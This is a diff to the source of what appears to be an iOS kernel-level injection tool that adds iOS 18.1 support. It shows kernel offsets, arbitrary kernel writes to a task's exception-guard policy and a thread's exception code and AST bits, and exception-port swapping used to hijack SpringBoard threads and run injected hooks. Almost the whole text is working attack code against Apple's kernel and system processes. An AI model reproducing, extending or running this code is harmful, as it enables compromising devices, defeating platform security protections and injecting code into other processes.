@@ -9,7 +9,7 @@
 //  2. Exception-port swap: thread_set_exception_ports(dummy thread of ours, ...) is validated against this app, then
 //     blocks on the dummy's mutex (faked as held). While it sleeps, the saved thread_ro pointer on its kernel stack
 //     is replaced with the one of a SpringBoard thread; released, the kernel installs our port on that thread.
-//  3. A guard exception of type 7 (plain exception_triage(EXC_GUARD), no kill) is armed on that thread (AST).
+//  3. A guard AST is armed on that thread: iOS 27 uses exception type 7; iOS 18.1 uses a nonfatal Mach-port guard.
 //  4. Its exception arrives here with the thread state. iOS 27 refuses a new state from another process while the
 //     thread is marked TH_IN_MACH_EXCEPTION (thread_set_state_internal, policy 15): the mark is cleared with one
 //     kernel store before every reply. Each reply makes the thread call one function and fault on return.
@@ -19,9 +19,9 @@
 //     EXCEPTION_DEFAULT (no thread state in the reply, so policy 15 does not apply): the entry point of hooks (Hook.m).
 // After that the kernel is not used again.
 //
-// Every store is one aligned qword (fc_kwrite64). A field of a thread that may run is only ever raised (one atomic
-// store); fields that have to go down belong to threads that sleep meanwhile. All reads stay inside one zone element
-// (kernel MTE: reading past an element panics).
+// Every store is one aligned qword (fc_kwrite64). A field of a thread that may run is only ever raised; fields that
+// have to go down belong to threads that sleep meanwhile. ClearSword preserves adjacent bytes with bounded RMW writes.
+// All reads stay inside one zone element (kernel MTE: reading past an element panics).
 #import <Foundation/Foundation.h>
 #include <mach/mach.h>
 #include <mach/machine.h>
@@ -59,10 +59,16 @@ typedef struct {
     uint32_t i_th_ctid;             // thread: ctid
     uint32_t i_tro_actions;         // thread_ro: exception actions (32 bytes each: port, flavor, behavior, ..)
     uint32_t i_proc_name;           // proc: p_name
+    uint32_t i_task_exc_guard;      // task: task_exc_guard
+    uint32_t i_th_cpu_data;         // thread: machine.cpu_data
 } inj_offsets_t;
 static inj_offsets_t g_off; static const inj_offsets_t *const O = &g_off; static int g_kerr, g_writes; static double g_t0; static BOOL g_lara_ios18_1;
 #define STEP(fmt, ...) L(@"[INJ] %4.1f s, %2d writes: " fmt, CFAbsoluteTimeGetCurrent() - g_t0, g_writes, ##__VA_ARGS__)
 #define CHECK(c, fmt, ...) do { if (!(c)) { L(@"[INJ] FAILED: " fmt, ##__VA_ARGS__); return -1; } } while (0)
+#define TASK_EXC_GUARD_MP_DELIVER 0x10u
+#define TASK_EXC_GUARD_MP_CORPSE  0x40u
+#define TASK_EXC_GUARD_MP_FATAL   0x80u
+#define LARA_GUARD_INVALID_RIGHT  0x200001000000f503ull
 
 // ---------------- kernel helpers ----------------
 // Reads are copied out 16 bytes at a time (about 10 ms each); no read may cross the end of a zone element.
@@ -76,6 +82,72 @@ static int kw(const char *what, uint64_t a, uint64_t v) { g_writes++; int e = fc
 // a message instead of a read of a wild address, which would panic.
 static uint64_t g_task;
 static int kp_ok(uint64_t p) { return p && !(p & 7) && ((p >> 40) & 0xffff) == ((g_task >> 40) & 0xffff); }
+static int task_guard_policy_write(uint64_t task, uint32_t policy) {
+    uint64_t addr = task + O->i_task_exc_guard, aligned = addr & ~7ull, q = 0, verify = 0;
+    if (!O->i_task_exc_guard || kr(aligned, &q, sizeof(q))) return -1;
+    uint64_t next = (q & 0xffffffffull) | ((uint64_t)policy << 32);
+    if (kw("task exception guard policy", aligned, next) || kr(aligned, &verify, sizeof(verify))) return -1;
+    if ((uint32_t)(verify >> 32) != policy) {
+        L(@"[INJ] task exception guard policy readback 0x%x, expected 0x%x", (uint32_t)(verify >> 32), policy);
+        return -1;
+    }
+    return 0;
+}
+static int task_guard_policy_enable(uint64_t task, uint32_t *original) {
+    uint64_t addr = task + O->i_task_exc_guard, aligned = addr & ~7ull, q = 0;
+    if (!O->i_task_exc_guard || kr(aligned, &q, sizeof(q))) return -1;
+    uint32_t before = (uint32_t)(q >> 32);
+    uint32_t after = (before & ~(TASK_EXC_GUARD_MP_CORPSE | TASK_EXC_GUARD_MP_FATAL)) | TASK_EXC_GUARD_MP_DELIVER;
+    *original = before;
+    if (task_guard_policy_write(task, after)) {
+        if (task_guard_policy_write(task, before))
+            L(@"[INJ] WARNING: failed to restore task exception guard policy after setup failure");
+        return -1;
+    }
+    L(@"[INJ] nonfatal Mach-port guard delivery enabled (0x%x -> 0x%x)", before, after);
+    return 0;
+}
+static void restore_guard_code(uint64_t address, uint64_t original) {
+    uint64_t current = 0;
+    if (kr(address, &current, sizeof(current))) {
+        L(@"[INJ] cannot read guard code while restoring it");
+        return;
+    }
+    if (current == original) return;
+    if (current != LARA_GUARD_INVALID_RIGHT) {
+        L(@"[INJ] guard code changed to 0x%llx; leaving it untouched", current);
+        return;
+    }
+    if (kw("restore guard exception code", address, original))
+        L(@"[INJ] WARNING: failed to restore guard exception code");
+}
+static void propagate_guard_ast_if_active(uint64_t thread) {
+    if (!O->i_th_cpu_data) return;
+    uint64_t cpu_data = 0, active = 0, pending = 0;
+    if (kr(thread + O->i_th_cpu_data, &cpu_data, sizeof(cpu_data))) {
+        L(@"[INJ] CPU AST propagation skipped: cannot read cpu_data");
+        return;
+    }
+    cpu_data = fc_strip(cpu_data);
+    if (!kp_ok(cpu_data)) {
+        L(@"[INJ] CPU AST propagation skipped: invalid cpu_data 0x%llx", cpu_data);
+        return;
+    }
+    if (kr(cpu_data + 0x30, &active, sizeof(active)) || fc_strip(active) != fc_strip(thread)) {
+        L(@"[INJ] CPU AST propagation skipped: thread 0x%llx is not active on cpu_data 0x%llx (active 0x%llx)", thread, cpu_data, active);
+        return;
+    }
+    uint64_t addr = cpu_data + 0x48;
+    if (kr(addr, &pending, sizeof(pending))) return;
+    g_writes++;
+    if (fc_kwrite64("processor guard AST", addr, pending | (0x1000ull << 32), 1)) return;
+    uint64_t verify = 0;
+    if (kr(addr, &verify, sizeof(verify)) || !((verify >> 32) & 0x1000)) {
+        L(@"[INJ] processor guard AST readback failed (0x%llx)", verify);
+        return;
+    }
+    L(@"[INJ] guard AST propagated to the active CPU (pending 0x%x -> 0x%x)", (uint32_t)(pending >> 32), (uint32_t)(verify >> 32));
+}
 // A kalloc array pointer (is_table) keeps its size in its low bits and its kind in one address bit, the one below
 // the sign bits: bit 46 on kernels with 47-bit addresses, bit 38 with 39-bit ones. Bit set: an element of a zone,
 // size class in the low 5 bits. Bit clear: whole pages, page count in the low 14 bits, and the bit belongs back in.
@@ -426,6 +498,7 @@ static int inj_discover(void) {
         g_lara_ios18_1 = YES;
         d.i_task_space = 0x318; d.i_space_table = 0x20; d.i_port_receiver = 0x40;
         d.i_th_options = 0x70; d.i_th_kstack = 0x98; d.i_th_jop = 0x160;
+        d.i_task_exc_guard = 0x5dc; d.i_th_cpu_data = 0x140;
         // thread+0x98 is kernel_stack (the 16-KB allocation base); machine.kstackptr is a signed top pointer.
         // Three thread_ro port slots and the CSR self-port precede tro_exc_actions.
         d.i_tro_actions = 0x50; d.i_proc_name = 0x57D;
@@ -715,30 +788,58 @@ static int bootstrap_main(void) {
 
     // target mode: every candidate thread is armed (which of them runs first after the app is opened is not known);
     // the first to raise its exception is used, the others get their state back unchanged
+    uint32_t original_guard_policy = 0; int guard_policy_changed = 0; uint64_t original_guard_code = 0;
     for (int ci = 0; ci < (g_target && !g_live ? g_ncand : 1); ci++) {
     if (g_target && !g_live) { X = g_candX[ci]; X_tro = g_candT[ci]; g_X = X; }
     int sw = swap_ports(X_tro, EXC_MASK_BAD_ACCESS | EXC_MASK_GUARD, g_E1, EXCEPTION_STATE | MACH_EXCEPTION_CODES);
     if (sw) { if (g_inj_armed) break; return -1; }
     STEP("exception ports of that thread point to this app");
 
-    // guard AST (type 7): exception info first, then the AST bit (AST_MACH_EXCEPTION, bit 12 of the word before the
-    // mutex). The qword there is {three bytes, active bits, AST word}: setting a bit of the AST word raises its value,
-    // so it goes in with one atomic store while the thread may be running.
+    // The exception info is written before the AST bit. The qword there is {three bytes, active bits, AST word};
+    // setting the AST bit only raises its value while the thread may be running.
     { uint64_t M = X + O->i_th_mutex, E = X + O->i_th_excinfo, lo = E - 0x20; static const uint8_t z[24];
       if (kr(lo, w, WIN)) return -1; const uint8_t *m = w + (M - lo);
       if (g_lara_ios18_1) {
           L(@"[INJ] legacy guard exception code before write: 0x%llx", *(uint64_t *)(w + 0x20));
+          original_guard_code = *(uint64_t *)(w + 0x20);
       } else {
           CHECK(!memcmp(w + 0x20, z, 24), "thread exception info changed meanwhile");
       }
       CHECK(!(*(uint32_t *)(m - 4) & ~apc) && *(uint32_t *)(m + 4) == mutex_context, "thread mutex changed meanwhile");
       if (g_lara_ios18_1) {
-          if (kw("guard exception code", E, 0xE000000000dbba00ull)) return -1;
+          if (kw("guard exception code", E, LARA_GUARD_INVALID_RIGHT)) {
+              restore_guard_code(E, original_guard_code);
+              return -1;
+          }
+          uint64_t code = 0;
+          if (kr(E, &code, sizeof(code)) || code != LARA_GUARD_INVALID_RIGHT) {
+              L(@"[INJ] FAILED: legacy guard exception code readback 0x%llx", code);
+              restore_guard_code(E, original_guard_code);
+              return -1;
+          }
       } else if (kw("exception info", E, 23) || kw("exception code", E + 8, 0xE000000000dbba00ull)) return -1;
       uint64_t a8[2]; if (kr(M - 8, a8, 16)) return -1;
       CHECK(!((a8[0] >> 32) & ~(uint64_t)apc) && (uint32_t)(a8[1] >> 32) == mutex_context,
             "AST word / mutex changed (0x%llx 0x%llx)", a8[0], a8[1]);
-      g_writes++; if (fc_kwrite64("AST", M - 8, a8[0] | (0x1000ull << 32), 1)) return -1; }      // the thread may consume the AST at once
+      if (g_lara_ios18_1 && !guard_policy_changed) {
+          if (task_guard_policy_enable(SBT, &original_guard_policy)) {
+              restore_guard_code(E, original_guard_code);
+              return -1;
+          }
+          guard_policy_changed = 1;
+      }
+      g_writes++;
+      if (fc_kwrite64("AST", M - 8, a8[0] | (0x1000ull << 32), 1)) {
+          if (guard_policy_changed && !g_inj_armed) {
+              if (task_guard_policy_write(SBT, original_guard_policy))
+                  L(@"[INJ] WARNING: failed to restore task exception guard policy after AST write failure");
+              else guard_policy_changed = 0;
+          }
+          if (g_lara_ios18_1) restore_guard_code(E, original_guard_code);
+          return -1;
+      }
+      if (g_lara_ios18_1) propagate_guard_ast_if_active(X);
+    }      // the thread may consume the AST at once
     if (g_target && !g_live) { g_inj_armed++; STEP("target thread 0x%llx armed (%d of %d)", X, ci + 1, g_ncand); }
     }
     if (g_target && !g_live) { STEP("target threads armed: the next return to user mode raises an exception to this app; no kernel access is needed from here on"); return 2; }
@@ -751,9 +852,32 @@ static int bootstrap_main(void) {
         int lock_error = kr(X + O->i_th_mutex + 8, &lock_state, sizeof(lock_state));
         L(@"[INJ] after 90 s thread 0x%llx: guard %d/0x%llx AST %d/0x%x options %d/0x%x lock %d/0x%llx",
           X, guard_error, guard, ast_error, ast, options_error, options, lock_error, lock_state);
+        if (g_lara_ios18_1) {
+            if (!ast_error && (ast & 0x1000)) {
+                uint64_t word = 0, addr = X + O->i_th_mutex - 8;
+                if (kr(addr, &word, sizeof(word))) {
+                    L(@"[INJ] WARNING: failed to read timed-out guard AST for cleanup");
+                } else {
+                    g_writes++;
+                    if (fc_kwrite64("clear timed-out guard AST", addr,
+                                    word & ~(0x1000ull << 32), 1))
+                        L(@"[INJ] WARNING: failed to clear timed-out guard AST");
+                }
+            }
+            restore_guard_code(X + O->i_th_excinfo, original_guard_code);
+        }
+    }
+    if (guard_policy_changed) {
+        if (task_guard_policy_write(SBT, original_guard_policy))
+            L(@"[INJ] WARNING: failed to restore task exception guard policy (original 0x%x)", original_guard_policy);
+        else {
+            L(@"[INJ] task exception guard policy restored to 0x%x", original_guard_policy);
+            guard_policy_changed = 0;
+        }
     }
     CHECK(got, "no exception from SpringBoard within 90 s");
-    CHECK(g_cur.exc == EXC_GUARD && ((uint64_t)g_cur.code[0] >> 61) == 7, "unexpected first exception %d %llx", g_cur.exc, g_cur.code[0]);
+    CHECK(g_cur.exc == EXC_GUARD && ((uint64_t)g_cur.code[0] >> 61) == (g_lara_ios18_1 ? 1 : 7),
+          "unexpected first exception %d %llx", g_cur.exc, g_cur.code[0]);
     if (g_target && (int)(g_cur.st.flags & 1) != g_nopac) { g_orig = g_cur.st; int e = slow_reply(&g_orig);
         CHECK(0, "the target's thread state has flags 0x%x: %s (thread sent back unchanged: %d)", g_cur.st.flags, g_nopac ? "it is an arm64e process - run without nopac" : "it is an arm64 process - run with nopac", e); }
     g_orig = g_cur.st; g_csp = ((g_orig.sp & USTRIP) - 0x1000) & ~0xfull;
